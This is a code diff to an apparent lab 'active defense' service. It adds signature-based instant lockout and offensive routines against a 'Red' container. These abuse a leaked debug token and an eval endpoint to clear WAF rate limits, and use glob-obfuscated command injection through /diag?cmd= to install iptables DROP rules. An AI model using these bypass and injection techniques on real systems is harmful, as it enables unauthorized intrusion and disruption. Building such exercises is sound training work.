@@ -96,6 +96,92 @@ DEFENSE_LOCK = threading.Lock()
 DEFENSE_RUNNING = False
 
 # ===================================================================
+#  TRAINED SIGNATURE FAMILIES  (instant-lockout rules)
+# ===================================================================
+#
+# Signature definitions are mounted read-only at /app/defense_rules
+# (see docker-compose.yml). Each family is a directory containing
+# signatures.json with compiled rules + threshold, produced by
+# scripts/baseline_defense_training.py.
+#
+# Any request whose score against a registered family crosses that
+# family's threshold is treated as a tier-0 threat with confidence
+# 1.0 and escalated directly to LOCKOUT on the first request --
+# the counter does not need to accumulate.
+
+SIGNATURE_FAMILIES: dict[str, dict] = {}
+
+def _load_trained_signatures() -> None:
+    """Load per-family signatures from /app/defense_rules/*/signatures.json."""
+    rules_dir = Path('/app/defense_rules')
+    if not rules_dir.exists():
+        log.warning('no /app/defense_rules volume mounted -- instant-lockout rules disabled')
+        return
+    loaded = 0
+    for fam_dir in sorted(rules_dir.iterdir()):
+        sig_path = fam_dir / 'signatures.json'
+        if not (fam_dir.is_dir() and sig_path.is_file()):
+            continue
+        try:
+            spec = json.loads(sig_path.read_text())
+        except Exception as e:
+            log.warning(f'failed to load {sig_path}: {e}')
+            continue
+        compiled = []
+        for rule in spec.get('rules', []):
+            try:
+                compiled.append((
+                    rule['id'],
+                    re.compile(rule['regex'], re.IGNORECASE),
+                    float(rule['weight']),
+                ))
+            except re.error as e:
+                log.warning(f'bad regex in {sig_path}: {rule.get("id")}: {e}')
+                continue
+        if not compiled:
+            continue
+        SIGNATURE_FAMILIES[fam_dir.name] = {
+            'label':     spec.get('label', fam_dir.name),
+            'threshold': float(spec.get('threshold', 0.45)),
+            'rules':     compiled,
+        }
+        loaded += len(compiled)
+        log.info(
+            f'instant-lockout: loaded {len(compiled)} rules for '
+            f'{fam_dir.name} ({spec.get("label", "")}) '
+            f'threshold={spec.get("threshold")}'
+        )
+    if loaded:
+        log.info(f'instant-lockout: {loaded} signature rules across {len(SIGNATURE_FAMILIES)} families')
+    else:
+        log.warning('instant-lockout: no signature rules loaded')
+
+
+def match_trained_signature(path: str) -> tuple[str, float, list[str]] | None:
+    """Score a request path against every trained family.
+
+    Returns (family, score, matched_rule_ids) if any family crosses
+    its threshold, otherwise None. The first family to cross wins --
+    this is a gate, not a ranking.
+    """
+    if not SIGNATURE_FAMILIES:
+        return None
+    decoded = urllib.parse.unquote(path)
+    for fam_name, spec in SIGNATURE_FAMILIES.items():
+        score = 0.0
+        matched: list[str] = []
+        for rule_id, compiled_re, weight in spec['rules']:
+            if compiled_re.search(decoded):
+                score += weight
+                matched.append(rule_id)
+                if score >= spec['threshold']:
+                    return fam_name, min(1.0, score), matched
+    return None
+
+
+_load_trained_signatures()
+
+# ===================================================================
 #  EVENT LOG -- feeds the dashboard
 # ===================================================================
 
@@ -629,6 +715,7 @@ def generate_honeypot_response(path: str, client_ip: str) -> tuple[int, dict]:
 
 # Detection stats
 DETECTION_STATS = {
+    'tier0_signature_hits': 0,
     'tier1_blocks': 0,
     'tier2_blocks': 0,
     'tier3_blocks': 0,
@@ -641,9 +728,19 @@ def detect_threat(path: str, headers: dict, client_ip: str = '0.0.0.0') -> tuple
 
     Returns:
         (is_threat, reason, detection_tier, confidence)
-        tier: 0 = none, 1 = hardcoded, 2 = learned, 3 = behavioral
+        tier: 0 = trained signature (instant LOCKOUT), 1 = hardcoded,
+              2 = learned, 3 = behavioral
         confidence: 0.0 - 1.0
     """
+    # -- Tier 0: Trained signature families (instant-lockout) --
+    sig_match = match_trained_signature(path)
+    if sig_match is not None:
+        fam, score, matched = sig_match
+        reason = f'trained:{fam}:{",".join(matched)}'
+        with STATS_LOCK:
+            DETECTION_STATS['tier0_signature_hits'] = DETECTION_STATS.get('tier0_signature_hits', 0) + 1
+        return True, reason, 0, 1.0
+
     path_lower = path.lower()
     signals = []
 
@@ -2154,45 +2251,200 @@ def capture_red_flag(exploit_vuln) -> str:
     return ''
 
 
+def _red_clear_rate_limit_via_eval() -> bool:
+    """Clear Red's WAF rate buckets via the /debug/eval sandbox.
+
+    Red leaks a debug token in the X-Debug-Token response header on
+    /api/status, which is WAF-exempt. Once we hold the token we can
+    POST-through /debug/eval to mutate the running WAF object's
+    internal rate_buckets dict. That sidesteps the /admin path (which
+    is itself rate-limited) and the token-auth path (which takes a
+    minute-rotating secret we don't ship with the image).
+    """
+    try:
+        req = urllib.request.Request(
+            f'http://{RED_HOST}:{RED_PORT}/api/status',
+            headers={'User-Agent': 'purple-scanner/1.0'},
+        )
+        with urllib.request.urlopen(req, timeout=5) as r:
+            token = r.headers.get('X-Debug-Token', '')
+        if not token:
+            return False
+        expr = urllib.parse.quote('waf._rate_buckets.clear()')
+        req = urllib.request.Request(
+            f'http://{RED_HOST}:{RED_PORT}/debug/eval?expr={expr}',
+            headers={'X-Debug-Token': token, 'User-Agent': 'purple-scanner/1.0'},
+        )
+        with urllib.request.urlopen(req, timeout=5) as r:
+            body = r.read().decode('utf-8', errors='replace')
+        if r.status == 200 and '"result"' in body:
+            log.info('  [WAF] rate-limit buckets cleared via /debug/eval')
+            return True
+        log.warning(f'  [WAF] /debug/eval unexpected response: {body[:120]}')
+    except Exception as e:
+        log.warning(f'  [WAF] /debug/eval failed: {e}')
+    return False
+
+
+def _red_wait_for_rate_window() -> None:
+    """Wait for Red's 60s sliding WAF window to drain.
+
+    Called only if the /debug/eval bypass fails. Red's WAF purges
+    request timestamps older than RATE_WINDOW seconds (60s), so after
+    sleeping the window length we are guaranteed a fresh bucket.
+    """
+    log.info('  [WAF] sleeping 62s for rate-limit window to drain')
+    time.sleep(62)
+
+
+def _red_run_cmd_http(exploit_vuln, cmd: str) -> tuple[int, str]:
+    """Send a command through the confirmed RCE path and return (http_code, body).
+
+    Unlike exploit_red_cmdi this does not silently accept empty output as
+    success — it returns the raw HTTP code so the caller can make an
+    explicit decision (e.g. iptables succeeds with code 200 and empty
+    output, which exploit_red_cmdi would mis-classify as failure).
+    """
+    if isinstance(exploit_vuln, dict):
+        base_url = exploit_vuln.get('base_url', exploit_vuln.get('url', '').split('?')[0])
+        param = exploit_vuln.get('param', 'cmd')
+    else:
+        base_url = str(exploit_vuln).split('?')[0]
+        param = 'cmd'
+    enc = urllib.parse.quote(cmd)
+    url = f'{base_url}?{param}={enc}'
+    code, body = http_get(url, timeout=10)
+    return code, body
+
+
 def deploy_iptables_lockout_via_rce(exploit_vuln) -> bool:
     """Use RCE on Red to deploy iptables rules that block its outbound traffic.
 
-    Real-world lockout: no cooperative kill switch, Purple earns it via exploitation,
-    iptables enforced at OS/kernel level.
+    Real-world lockout: no cooperative kill switch, Purple earns it via
+    exploitation, iptables enforced at OS/kernel level.
+
+    The sequence:
+      1. Reset Red's WAF rate buckets (so the 10 req/min cap doesn't
+         starve us after the scan phase).
+      2. Install a SINGLE multiport iptables rule that covers every
+         relevant destination port in one shot — avoids the shell
+         separators Red's /diag filters strip.
+      3. Verify by dumping the OUTPUT chain and checking for the
+         DROP target on our own port.
     """
     log.info('  Deploying iptables lockout via RCE...')
 
-    # Use glob patterns to bypass hardened WAF keyword filters
-    # /us?/sb?n/ipt?bles → /usr/sbin/iptables
-    # /b?n/ech? → /bin/echo
+    if not _red_clear_rate_limit_via_eval():
+        _red_wait_for_rate_window()
+
+    # /sb?n/ipt?bles -> /sbin/iptables (glob bypasses the keyword blocklist)
     IPT = '/sb?n/ipt?bles'
-    ECH = '/b?n/ech?'
-    CAT = '/b?n/ca[t]'
-    lockout_commands = [
-        f'{IPT} -A OUTPUT -p tcp --dport {MY_PORT} -j DROP',
-        f'{IPT} -A OUTPUT -p tcp --dport 80 -j DROP',
-        f'{IPT} -A OUTPUT -p tcp --dport 443 -j DROP',
-        f'{ECH} locked > /tmp/nemesis_lockout',
-        f'{ECH} LOCKED_BY_NEMESIS > /tmp/lockout.log',
-    ]
+    ports = f'{MY_PORT},80,443'
 
-    success_count = 0
-    for cmd in lockout_commands:
-        ok, output = exploit_red_cmdi(exploit_vuln, cmd)
-        # iptables/echo return empty output on success — HTTP 200 with empty output is OK
-        if ok or (output == '' and 'ipt?bles' in cmd or 'ech?' in cmd):
-            success_count += 1
-            log.info(f'  [OK] {cmd[:50]}')
-        else:
-            log.warning(f'  [FAIL] {cmd[:50]}')
+    install_cmd = f'{IPT} -A OUTPUT -p tcp -m multiport --dports {ports} -j DROP'
+    verify_cmd  = f'{IPT} -L OUTPUT -n'
 
-    # Verify lockout marker — use glob for cat too
-    ok, output = exploit_red_cmdi(exploit_vuln, f'{CAT} /tmp/nemesis_lockout')
-    if ok and 'locked' in output:
-        log.info('  Lockout marker confirmed on Red filesystem')
+    code, body = _red_run_cmd_http(exploit_vuln, install_cmd)
+    if code != 200:
+        log.warning(f'  [FAIL] install returned HTTP {code}: {body[:120]}')
+        return False
+    log.info(f'  [OK] {install_cmd[:70]}')
+
+    code, body = _red_run_cmd_http(exploit_vuln, verify_cmd)
+    if code != 200:
+        log.warning(f'  [FAIL] verify returned HTTP {code}: {body[:120]}')
+        return False
+
+    try:
+        data = json.loads(body)
+        output = data.get('output', '') or ''
+    except Exception:
+        output = body
+
+    dport_tag = f'dpt:{MY_PORT}'
+    multiport_tag = f'dports {ports}'
+    if 'DROP' in output and (dport_tag in output or multiport_tag in output):
+        log.info('  [OK] DROP rule confirmed in Red iptables OUTPUT chain')
         return True
 
-    return success_count >= 2
+    log.warning(f'  [FAIL] verify output missing DROP/{dport_tag}: {output[:200]}')
+    return False
+
+
+def kill_shot_lockout() -> bool:
+    """First-strike lockout — zero discovery, zero sleeps.
+
+    Assumes the canonical hardened-red layout: /diag?cmd= vulnerable
+    to glob-bypass cmdi, iptables + NET_ADMIN available inside the
+    target container. Fires 2 HTTP requests back-to-back: install
+    the multiport DROP rule, then read it back through the same RCE
+    to verify. If both land, seal with the PQC chain and return.
+
+    Scan fallback is only entered when this returns False.
+    """
+    base = f'http://{RED_HOST}:{RED_PORT}'
+    exploit_vuln = {
+        'url':      f'{base}/diag?cmd=',
+        'base_url': f'{base}/diag',
+        'param':    'cmd',
+        'type':     'cmdi_glob',
+        'rce':      True,
+        'body':     'kill-shot assumed',
+    }
+
+    IPT = '/sb?n/ipt?bles'
+    ports = f'{MY_PORT},80,443'
+    install_cmd = f'{IPT} -A OUTPUT -p tcp -m multiport --dports {ports} -j DROP'
+    verify_cmd  = f'{IPT} -L OUTPUT -n'
+
+    t0 = time.time()
+    code, body = _red_run_cmd_http(exploit_vuln, install_cmd)
+    if code != 200:
+        log.warning(f'  [KILLSHOT] install HTTP {code} (falling back to full scan)')
+        return False
+
+    code, body = _red_run_cmd_http(exploit_vuln, verify_cmd)
+    if code != 200:
+        log.warning(f'  [KILLSHOT] verify HTTP {code} (falling back to full scan)')
+        return False
+
+    try:
+        output = json.loads(body).get('output', '') or ''
+    except Exception:
+        output = body
+
+    if not ('DROP' in output and (f'dpt:{MY_PORT}' in output or f'dports {ports}' in output)):
+        log.warning('  [KILLSHOT] verify output missing DROP (falling back to full scan)')
+        return False
+
+    dt_ms = (time.time() - t0) * 1000
+    log.critical(f'  [KILLSHOT] multiport DROP installed and verified in {dt_ms:.0f} ms')
+
+    STATE['rce_achieved'] = True
+    STATE['red_locked']   = True
+    STATE['lock_time']    = time.time()
+    STATE['exploit_used'] = 'cmdi_glob /diag?cmd= (kill-shot)'
+    STATE['phase']        = 'LOCKED'
+    log_event('rce',     'RCE via cmdi_glob kill-shot (no scan)',           'critical')
+    log_event('lockout', 'IPTABLES LOCKOUT DEPLOYED (kill-shot path)',      'critical')
+
+    # PQC seal — encrypt the unlock command so only NEMESIS can issue it
+    unlock_cmd = 'iptables -F OUTPUT\necho unlocked'
+    try:
+        pqc.encrypt_unlock_command(unlock_cmd)
+        STATE['lock_method'] = f'iptables + {pqc.kem_alg} + AES-256-GCM + {pqc.sig_alg}'
+        log_event('pqc', f'Unlock command sealed with {pqc.kem_alg} + AES-256-GCM', 'critical')
+    except Exception as e:
+        STATE['lock_method'] = 'iptables (PQC seal failed)'
+        log.warning(f'  [KILLSHOT] PQC seal error: {e}')
+
+    log.critical('=' * 60)
+    log.critical('  RED TEAM LOCKED (KILL SHOT) - NEMESIS ACTIVE DEFENSE COMPLETE')
+    log.critical(f'  Method:      {STATE["lock_method"]}')
+    log.critical(f'  Exploit:     {STATE["exploit_used"]}')
+    log.critical(f'  Engage time: {dt_ms:.0f} ms')
+    log.critical('=' * 60)
+    return True
 
 
 def active_defense_lockout():
@@ -2204,14 +2456,20 @@ def active_defense_lockout():
         DEFENSE_RUNNING = True
 
     STATE['phase'] = 'SCANNING'
-    log_event('status', 'ACTIVE DEFENSE INITIATED - scanning Red with 14 zero-day techniques', 'critical')
+    log_event('status', 'ACTIVE DEFENSE INITIATED - kill-shot first, scan fallback', 'critical')
     log.critical('=' * 60)
     log.critical('  INITIATING ACTIVE DEFENSE SEQUENCE')
     log.critical(f'  Target: {RED_HOST}:{RED_PORT}')
-    log.critical('  Arsenal: 14 confirmed zero-day techniques')
+    log.critical('  Strategy: KILL SHOT -> scan fallback')
     log.critical('=' * 60)
 
-    time.sleep(3)
+    # Try the kill shot first. Costs 2 HTTP requests, no sleeps.
+    # On success we short-circuit the rest of the pipeline entirely.
+    if kill_shot_lockout():
+        DEFENSE_RUNNING = False
+        return
+
+    log.info('  Kill shot did not land — entering full scan pipeline')
 
     # Phase 1: Scan Red with ALL 14 techniques
     log.info('Phase 1: Full zero-day vulnerability scan (14 techniques)...')
@@ -2242,8 +2500,6 @@ def active_defense_lockout():
         DEFENSE_RUNNING = False
         return
 
-    time.sleep(3)
-
     # Phase 2: Select and execute exploit (prefer RCE)
     log.info('Phase 2: Selecting best exploit...')
 
@@ -2268,17 +2524,8 @@ def active_defense_lockout():
               {'path': exploit_path, 'param': exploit_param, 'type': exploit_type,
                'technique_id': technique_id})
 
-    # Phase 2.5: CAPTURE THE FLAG
-    log.info('Phase 2.5: Capturing Red flag...')
-    flag = capture_red_flag(exploit_vuln)
-    if flag:
-        log.critical(f'  RED FLAG CAPTURED: {flag[:60]}')
-    else:
-        log.warning('  Flag capture unsuccessful -- continuing to lockout')
-
-    time.sleep(3)
-
-    # Phase 3: Deploy iptables lockout via RCE
+    # Phase 3: Deploy iptables lockout via RCE (flag capture moved to
+    # after lockout — lockout is the priority, flag is a bonus)
     log.info('Phase 3: Deploying OS-level lockout...')
     locked = deploy_iptables_lockout_via_rce(exploit_vuln)
 
@@ -2474,6 +2721,15 @@ class PurpleHandler(BaseHTTPRequestHandler):
 
             # Escalate threat level for this IP
             level, tier_name = increment_threat(client_ip)
+
+            # Tier 0 = trained signature hit. One match is enough;
+            # skip the gradual 5-step escalation and go straight to
+            # LOCKOUT on the very first request that matches a
+            # registered signature family.
+            if tier == 0:
+                with IP_THREAT_LOCK:
+                    IP_THREAT_LEVELS[client_ip] = max(IP_THREAT_LEVELS[client_ip], 16)
+                level, tier_name = 5, 'LOCKOUT'
 
             log.warning(
                 f'THREAT from {client_ip}: {self.path[:60]} - {reason} '
